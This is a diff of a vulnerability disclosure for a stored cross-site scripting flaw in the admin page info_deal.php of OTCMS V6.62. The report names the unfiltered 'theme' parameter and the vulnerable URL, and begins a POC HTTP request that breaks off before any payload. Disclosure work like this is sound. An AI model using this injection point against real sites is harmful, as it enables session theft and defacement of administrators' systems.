@@ -1,11 +1,11 @@
-**1、Vulnerability Description**
+* **1、Vulnerability Description**
 A background storage type xss vulnerability exists in the web application in otcms V6.62. Vulnerability URL: http://127.0.0.1/admin/OTCMS-php-v6.62/OTCMS_PHP_V6.62_20220820/admin/info_deal.php?mudi=add&nohrefStr=close , malicious xss statements can be inserted, and can be temporarily resolved by adding xss statements to filter the package.
-**2、Vulnerability Analysis**
+* **2、Vulnerability Analysis**
 In/OTCMS php v6.62/OTCMS_ PHP_ V6.62_ 20220820/admin/info_ deal.php? In mudi=add&nohrefStr=close
 The&theme is not regularly filtered,
 Adding malicious xss statements to the&theme parameter in the request can be used successfully to insert malicious xss statements
 ![image](https://user-images.githubusercontent.com/37207750/229050701-b77cf38d-28fe-4ee6-8827-5bd7b9a3b7e8.png)
-**3、Vulnerability Verification Process**
+* **3、Vulnerability Verification Process**
 **POC**
 POST /OTCMS-php-v6.62/OTCMS_PHP_V6.62_20220820/admin/info_deal.php?mudi=rev&nohrefStr=close HTTP/1.1
 Host: 
